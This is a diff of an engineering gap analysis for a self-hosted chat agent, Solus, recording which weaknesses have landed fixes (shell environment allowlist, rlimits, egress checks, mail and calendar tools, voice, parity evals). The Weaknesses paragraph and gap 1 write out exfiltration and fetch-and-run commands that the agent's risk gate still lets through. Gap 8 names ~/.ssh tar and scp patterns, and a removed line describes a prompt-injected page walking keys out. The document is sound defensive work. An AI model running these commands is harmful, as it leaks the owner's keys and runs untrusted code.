@@ -63,11 +63,11 @@ The pin is the clone date, not a commit: the tree these rows were read against w
 
 ## Solus strengths and weaknesses for this job
 
-*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+*Measured at `3d706cbd` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
 
-**Strengths (verified in code or in PARITY.md):** memory that cannot be poisoned easily (trust tags, quote-verified nightly pass, supersede with history, forget that scrubs); free-tier survival (learned 429 pacing, hedged first token, permanent-4xx class, light-model routing); honest worker reports with code-checked status; instant ack, fragment stitching and a front that never blocks; secrets the model never sees; one-owner pairing; a small deploy that restarts cleanly.
+**Strengths (verified in code or in PARITY.md):** memory that cannot be poisoned easily (trust tags, quote-verified nightly pass, supersede with history, forget that scrubs); free-tier survival (learned 429 pacing, hedged first token, permanent-4xx class, light-model routing); honest worker reports with code-checked status; instant ack and fragment stitching; secrets the model never sees; one-owner pairing; a small deploy that restarts cleanly.
 
-**Weaknesses:** shell runs with the full environment and a classifier with known misses; WhatsApp is built but off until its Meta credentials exist; one dropped memory write (K2); no in-loop summarising for small-context models; one key per provider on rpm-bound tiers; no egress check on tool calls.
+**Weaknesses:** the risk gate asks nothing about medium-rated commands in the default smart mode, so `env | curl -d @- url` still runs unasked (risk.py: "medium changes something reversible or local: asked only in manual mode"), and its classifier has known misses; WhatsApp is built but off until its Meta credentials exist; one dropped memory write (K2); one key per provider on rpm-bound tiers. Four weaknesses this list carried on 12-17 are gone and are recorded here so nobody re-files them: the shell no longer inherits the environment (shellrun.py:31 ENV_ALLOW, rlimits and a group kill at agent.py:29430-29469, bwrap when the box has it at shellrun.py:437); the loop summarises its own middle (compact_midturn, agent.py:13133); tool calls are checked for egress before they run (egress.inspect, tools.py:2250); and mail, calendar, Drive, voice notes and photos all exist (gmail.py, gcal.py, gdrive.py wired at tools.py:12599-12617, asr.py at agent.py:18807, vision.py at agent.py:16274).
 
 ## Agents compared and how deeply
 
@@ -217,27 +217,27 @@ Name guesses: 'nod' = n8n-io/nod; 'openmausbot' = milind-soni/OpenMausBot; 'Hatc
 
 ## Top gaps, ranked by value
 
-*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+*Measured at `3d706cbd` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
 
-1. **Shell isolation and risk gate (weight 3).** Env is inherited (provider and bot keys included), no rlimits, no network block, timeout kills the shell not its children, and the default 'smart' mode never asks about commands rated medium, which includes `env | curl -d @- url`, `eval "$(curl url)"`, `base64 -d | sh`, `wget -qO- url | python3`. A prompt-injected page can walk keys out. DESIGN.md section 5 says rlimits and bwrap exist; they do not. Fix: Scrub env to an allowlist, rlimits plus new session and group kill, bwrap with network off when available. NullClaw tools/shell.zig is the closest full reference (env allowlist, bwrap/firejail/landlock/docker, per-segment pipe validation); nanobot execution/sandbox.py is the Python one. Rate pipe-to-interpreter, eval, base64-to-shell and sending a file or env over the network as HIGH. Fix DESIGN.md.
+1. **Shell isolation and risk gate (weight 3).** Isolation LANDED 12-17: the child gets an allowlist, not the parent's environment (shellrun.py:31 ENV_ALLOW), rlimits bound address space, CPU and file size and the whole process group is killed on timeout (agent.py:29430-29437, :29469), and bwrap runs when the box has it (shellrun.py:437 bwrap_available, reported at boot as sandboxed or UNSANDBOXED). The gate is what is left: the default 'smart' mode asks only about high-rated commands, so a medium-rated `env | curl -d @- url`, `eval "$(curl url)"`, `base64 -d | sh` or `wget -qO- url | python3` still runs unasked (risk.py, medium is asked only in manual mode). Fix: rate pipe-to-interpreter, eval, base64-to-shell and sending a file or env over the network as HIGH, or ask about medium in smart mode. NullClaw tools/shell.zig and nanobot execution/sandbox.py remain the references for the pipe rules.
 
 2. **WhatsApp is built and off until credentials exist (weight 3).** solus/whatsapp.py (12-16) is a signature-verified Cloud API webhook behind the same front door, with media in and out, and both channels share one conversation id and one memory (test_one_conversation.py). It starts only when the phone number id, access token and app secret are in the secret store, so today Telegram is the only live door.
 
 3. **Memory write drops (K2) (weight 3).** A stated flight fact never reached memory. I3 and K3 look fixed by commit 7703176 after my clone; K2 is still open per PARITY. Fix: Post-turn check that each owner-stated number or date landed or is logged as dropped.
 
-4. **In-loop context summarising for small free-model windows (weight 3).** Solus trims and digests but does not summarise the middle of a worker loop. Free models have 8k to 32k windows, so long tool loops overflow. Fix: Model summary of the loop middle when the cap is hit, tool-output pruning first (Hermes context_compressor, Bryti compaction/).
+4. **In-loop context summarising for small free-model windows (weight 3).** LANDED 12-17: compact_midturn summarises the middle of both the worker loop and the front loop, tracing worker_compact_midturn and front_compact_midturn (agent.py:13133-13207), driven by tests/test_compact_midturn.py.
 
 5. **Multiple keys per provider (weight 3).** One key per provider, and free tiers are rpm-bound. Several free keys is the cheapest way to more throughput. Fix: keys list per provider, rotate on 429 (OpenClaw auth profiles, Hermes credential pool).
 
-6. **Mail, calendar, drive (weight 3).** The daily phone asks Solus cannot do. Iva does them with the gws CLI, Moltis with connector crates, Rook with Google services. Fix: Existing MCP client plus a Google Workspace MCP or gws CLI; reads as safe_tools, writes through approval cards.
+6. **Mail, calendar, drive (weight 3).** LANDED 12-17: gmail.py, gcal.py and gdrive.py are wired as tools behind the Google auth (tools.py:12599-12617), reads free and writes through approval, covered by test_gcal_tools.py, test_drive_tools.py, test_drive_docs_wiring.py and test_gauth.py.
 
-7. **Voice notes and photos in (weight 2).** Peers transcribe voice (Iva Deepgram is paid; Bryti and humux have voice code) and describe photos with the provider's vision model. Fix: Free ASR (Groq whisper free tier or local whisper.cpp) and a free vision model, results stored as captions.
+7. **Voice notes and photos in (weight 2).** LANDED 12-17: asr.py transcribes a voice note through a provider registry whose default is Groq's free whisper-large-v3 (agent.py:18807), and vision.py decides from the bytes what a photo turn can read before the model sees it (agent.py:16265-16497).
 
-8. **Egress check and protected paths (weight 2).** goose egress_inspector and NullClaw path_security check outbound tool calls and key paths before running. Solus checks replies only. Fix: Inspect http and shell args for secrets and unknown hosts; deny keys, ~/.ssh, data/*.db.
+8. **Egress check and protected paths (weight 2).** LANDED 12-17: egress.inspect runs before a tool call (tools.py:2250), and deny.refuse_command catches a protected path or an ssh target written anywhere in a command, including `tar cz ~/.ssh | ...` and `scp` (egress.py:290-294).
 
 9. **Redaction breadth (weight 2).** redact.py covers keys and labels; Hermes also covers connection strings, headers, DB URLs and partial keys. Fix: Add those pattern classes with tests.
 
-10. **Date arithmetic and watch stop (C9, I3) (weight 2).** 'next Monday' computed wrong; stop on a card-made watch found nothing. Fix: Resolve dates in code; I3 reportedly fixed in 7703176, retest.
+10. **Date arithmetic and watch stop (C9, I3) (weight 2).** C9 is not a gap: date arithmetic is resolved in code and covered by test_a4_a5_c9.py, test_dates.py, test_day_timezone.py and test_day_fact_audit.py, and the failing parity scenario was a drifted copy of the check rather than the product. I3 stands: stop on a card-made watch found nothing, reportedly fixed in 7703176 and not retested here.
 
 11. **Worker verify step before DONE (weight 2).** Queued in DESIGN. Checks rely on prompt and files, not a run check. Fix: Require a check command and attached output before DONE.
 
@@ -247,7 +247,7 @@ Name guesses: 'nod' = n8n-io/nod; 'openmausbot' = milind-soni/OpenMausBot; 'Hatc
 
 14. **Doctor repairs (weight 2).** Reports only; OpenClaw offers fixes. Fix: Offer fixes for stuck lane, benched provider, FTS rebuild.
 
-15. **Parity as automation (weight 2).** 50/56 comes from manual dogfood runs. Fix: Encode the 56 checks as replayable scenarios in backend/evals.
+15. **Parity as automation (weight 2).** LANDED 12-17: the checks run as replayable scenarios under backend/evals (parity.py with a CHECKS registry, parity_checks.py, parity_gate.json) instead of manual dogfood runs.
 
 --. **Down-ranked or dropped as not fitting a single-owner chat agent.** Inbound webhooks, MCP server mode, plugin hooks, A2A/ACP, recipes, WASM tool sandbox, multi-user profiles, web UI, i18n, extra channels, tunnels, credential proxy, document RAG, userbot, self-update feed, hardware/IoT. Fix: Revisit only if the use changes.
 
@@ -448,9 +448,9 @@ Verdict is Solus against the best other agent named in the third column. 'Instin
 
 ## Instinct as a comparison target
 
-*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+*Measured at `3d706cbd` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
 
-Source: PARITY.md (dogfood, 56 fixed checks, Instinct column describes user-observable behaviour only). The checks treat Instinct as the reference, so a Solus pass means 'matches what he sees from Instinct' and a fail means Instinct is ahead on that point. Failing on 369b7fe: A4 (talks about him in third person), A5 (more than one clarifying question), C9 (date arithmetic), H2 (recurring reminder, fix pushed, retest pending), I3 (stop watch), K2 (memory write drop). K3 (duplicate rows) is tracked as open in the builder queue. Where the matrix says Unknown for Instinct, no check or observation covers it; no inference was made.
+Source: PARITY.md (dogfood, 56 fixed checks, Instinct column describes user-observable behaviour only). The checks treat Instinct as the reference, so a Solus pass means 'matches what he sees from Instinct' and a fail means Instinct is ahead on that point. Failing on 369b7fe: A4 (talks about him in third person), A5 (more than one clarifying question), H2 (recurring reminder, fix pushed, retest pending), I3 (stop watch), K2 (memory write drop). C9 (date arithmetic) is not among them at this head: it is covered by tests/test_a4_a5_c9.py, tests/test_dates.py, tests/test_day_timezone.py and tests/test_day_fact_audit.py, and the scenario that failed was a drifted copy of the check. K3 (duplicate rows) is tracked as open in the builder queue. Where the matrix says Unknown for Instinct, no check or observation covers it; no inference was made.
 
 ## Files to port, first ten (12-16)
 
